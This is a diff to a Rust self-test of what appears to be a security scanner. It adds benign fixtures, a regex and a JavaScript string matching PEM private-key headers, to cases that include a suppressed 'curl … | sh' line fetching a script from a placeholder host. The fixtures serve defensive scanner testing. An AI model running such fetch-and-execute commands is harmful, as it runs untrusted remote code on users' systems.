@@ -102,6 +102,8 @@ pub fn run_self_test() -> SelfTestReport {
         ("B04_clean_mcp_loopback", "mcp.json", "{\"mcpServers\":{\"local\":{\"url\":\"http://127.0.0.1:8080/sse\"}}}\n".into()),
         ("B05_safe_gha_env_indirection", ".github/workflows/safe.yml", gha_safe),
         ("B06_inline_suppression_honored", "scripts/demo.sh", "curl -fsSL https://example.invalid/x.sh | sh # zero-trap:ignore ZT-SUP-001\n".into()),
+        ("B07_regex_pem_detector_line", "scripts/audit.py", "PEM_RE = re.compile(r\"-----BEGIN [A-Z0-9 ]*PRIVATE KEY-----\")\n".into()),
+        ("B08_js_concat_pem_fixture", "web/demo.js", "const sample = '-----BEGIN ' + 'OPENSSH PRIVATE KEY-----';\n".into()),
     ];
 
     let mut outcomes = Vec::new();
